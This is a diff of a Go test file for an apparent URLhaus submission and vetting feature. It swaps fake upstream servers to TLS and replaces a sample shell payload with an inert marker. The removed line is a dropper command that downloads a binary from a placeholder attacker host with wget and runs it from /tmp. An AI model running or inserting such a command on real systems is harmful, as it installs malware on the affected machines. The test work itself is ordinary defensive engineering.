@@ -40,8 +40,8 @@ func seedURLhausArtifact(t *testing.T, s *Server, dir, name, url, content string
 	return path
 }
 
-const shellPayload = "#!/bin/sh\n# dropper\ncd /tmp; wget http://evil.tld/x86; chmod +x x86; ./x86\n" +
-	"# padding to clear the 64-byte floor ------------------------------\n"
+const shellPayload = "#!/bin/sh\n# xmrig synthetic marker only; no command executes\n" +
+	"# padding so the inert sample passes the minimum size check\n"
 
 func TestURLhausPanelSurfacesVetDecisions(t *testing.T) {
 	s := newIntelTestServer(t, nil)
@@ -236,7 +236,7 @@ func TestURLhausSubmitRejectsIneligibleURL(t *testing.T) {
 // lands in the dedup ledger.
 func TestURLhausSubmitAllSendsOnlyVettedURLs(t *testing.T) {
 	var bodies []string
-	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	upstream := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		// The duplicate pre-check shares the fake upstream; answer it so the
 		// test never reaches the real URLhaus lookup API.
 		if r.URL.Path == "/lookup" {
@@ -306,7 +306,7 @@ func TestURLhausSubmitAllSendsOnlyVettedURLs(t *testing.T) {
 func TestURLhausSubmitReportsAlreadyListed(t *testing.T) {
 	var submitHits int
 	var mu sync.Mutex
-	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	upstream := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if r.URL.Path == "/lookup" {
 			_, _ = w.Write([]byte(`{"query_status":"ok"}`))
 			return
@@ -351,7 +351,7 @@ func TestURLhausSubmitReportsAlreadyListed(t *testing.T) {
 // A failed submission must surface a safe cause, not just "see server logs" —
 // in the response and in the server log.
 func TestURLhausSubmitErrorNamesSafeCause(t *testing.T) {
-	upstream := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+	upstream := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if r.URL.Path == "/lookup" {
 			_, _ = w.Write([]byte(`{"query_status":"no_results"}`))
 			return
